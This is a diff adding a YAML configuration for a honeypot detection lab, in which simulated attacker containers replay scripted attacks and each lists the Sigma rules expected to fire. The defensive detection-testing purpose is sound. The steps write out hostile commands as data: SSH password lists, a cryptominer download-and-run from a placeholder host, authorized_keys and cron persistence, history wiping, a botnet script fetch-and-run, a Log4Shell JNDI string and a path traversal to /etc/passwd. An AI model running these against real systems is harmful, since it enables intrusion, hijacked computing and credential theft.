@@ -1,0 +1,129 @@
+# The simulated attackers. Each one is its own container with its own fixed address on the
+# closed Docker network, so the honeypot sees nine different source addresses.
+#
+# `place` is an invented label for the map page: every container runs on the same machine.
+# Private addresses have no real location, so the map shows these labels and says so.
+#
+# `expect` lists the Sigma rules that must fire for this attacker and no others.
+# All addresses and domains inside the commands are reserved for documentation
+# (203.0.113.0/24, example.net): nothing real is named and nothing is fetched.
+
+target: 172.30.0.10
+
+attackers:
+  - id: a1
+    name: SSH password guesser
+    ip: 172.30.0.21
+    delay: 0
+    place: {label: "Frankfurt, Germany", lat: 50.11, lon: 8.68}
+    steps:
+      - ssh_guess: {users: [root, admin], passwords: [123123, password, qwerty, toor, root, 1q2w3e, admin123, 111111, abc123, letmein, 12345, P@ssw0rd, changeme, test], per_connection: 3, pause: 0.25}
+    expect: [hp_ssh_bruteforce]
+
+  - id: a2
+    name: Credential stuffer
+    ip: 172.30.0.22
+    delay: 4
+    place: {label: "Sao Paulo, Brazil", lat: -23.55, lon: -46.63}
+    steps:
+      - ssh_pairs: {pairs: [[oracle, oracle], [postgres, postgres], [git, git], [deploy, deploy123], [ftpuser, ftpuser], [minecraft, minecraft], [hadoop, hadoop], [user, user1234], [test, test]], per_connection: 3, pause: 0.4}
+    expect: [hp_credential_stuffing]
+
+  - id: a3
+    name: Miner dropper
+    ip: 172.30.0.23
+    delay: 8
+    place: {label: "Shanghai, China", lat: 31.23, lon: 121.47}
+    steps:
+      - ssh_login: {user: root, password: "123456"}
+      - shell:
+          - uname -a
+          - cat /proc/cpuinfo | grep name | wc -l
+          - cd /tmp
+          - wget http://203.0.113.50/xmrig -O /tmp/.kswapd
+          - chmod +x /tmp/.kswapd
+          - nohup /tmp/.kswapd -o stratum+tcp://pool.example.net:3333 -u wallet1 &
+          - exit
+    expect: [hp_default_account_login, hp_discovery_commands, hp_ingress_tool_transfer, hp_chmod_executable, hp_cryptominer]
+
+  - id: a4
+    name: Persistence kit
+    ip: 172.30.0.24
+    delay: 13
+    place: {label: "Amsterdam, Netherlands", lat: 52.37, lon: 4.9}
+    steps:
+      - ssh_login: {user: pi, password: raspberry}
+      - shell:
+          - mkdir -p ~/.ssh
+          - echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCexampleonlynotarealkey simulated" >> ~/.ssh/authorized_keys
+          - (crontab -l 2>/dev/null; echo "*/5 * * * * /tmp/.x") | crontab -
+          - unset HISTFILE; history -c
+          - exit
+    expect: [hp_default_account_login, hp_ssh_authorized_keys, hp_cron_persistence, hp_history_cleared]
+
+  - id: a5
+    name: IoT botnet over Telnet
+    ip: 172.30.0.25
+    delay: 17
+    place: {label: "Hanoi, Vietnam", lat: 21.03, lon: 105.85}
+    steps:
+      - telnet: {pairs: [[root, xc3511], [root, 888888], [admin, admin]]}
+      - shell:
+          - enable
+          - system
+          - shell
+          - sh
+          - /bin/busybox HCHILE
+          - cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh
+          - exit
+    expect: [hp_default_account_login, hp_busybox_probe, hp_ingress_tool_transfer, hp_chmod_executable, hp_shell_script_run]
+
+  - id: a6
+    name: Web vulnerability scanner
+    ip: 172.30.0.26
+    delay: 21
+    place: {label: "Ashburn, United States", lat: 39.04, lon: -77.49}
+    steps:
+      - http:
+          user_agent: "Mozilla/5.0 zgrab/0.x"
+          get: [/, /.env, /wp-login.php, /phpmyadmin/index.php, /.git/config, /HNAP1/, /boaform/admin/formLogin, /actuator/health]
+          pause: 0.3
+    expect: [hp_web_vuln_scan, hp_secrets_file_probe]
+
+  - id: a7
+    name: Web exploit thrower
+    ip: 172.30.0.27
+    delay: 25
+    place: {label: "Bucharest, Romania", lat: 44.43, lon: 26.1}
+    steps:
+      - http:
+          user_agent: "${jndi:ldap://203.0.113.9:1389/Exploit}"
+          get: [/]
+          pause: 0.3
+      - http:
+          user_agent: "curl/8.5.0"
+          get: ["/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"]
+          post: {path: /login, form: {username: admin, password: admin}}
+          pause: 0.3
+    expect: [hp_log4shell_string, hp_path_traversal]
+
+  - id: a8
+    name: Slow guesser (under the threshold)
+    ip: 172.30.0.28
+    delay: 6
+    place: {label: "Lima, Peru", lat: -12.05, lon: -77.04}
+    steps:
+      - ssh_guess: {users: [root], passwords: [iquique, chile2026, zofri, cavancha, tamarugal], per_connection: 1, pause: 5}
+    expect: []
+
+  - id: n1
+    name: Ordinary visitor
+    ip: 172.30.0.29
+    delay: 10
+    place: {label: "Santiago, Chile", lat: -33.45, lon: -70.67}
+    steps:
+      - http:
+          user_agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Firefox/133.0"
+          get: [/, /favicon.ico, /robots.txt]
+          pause: 1
+    expect: []
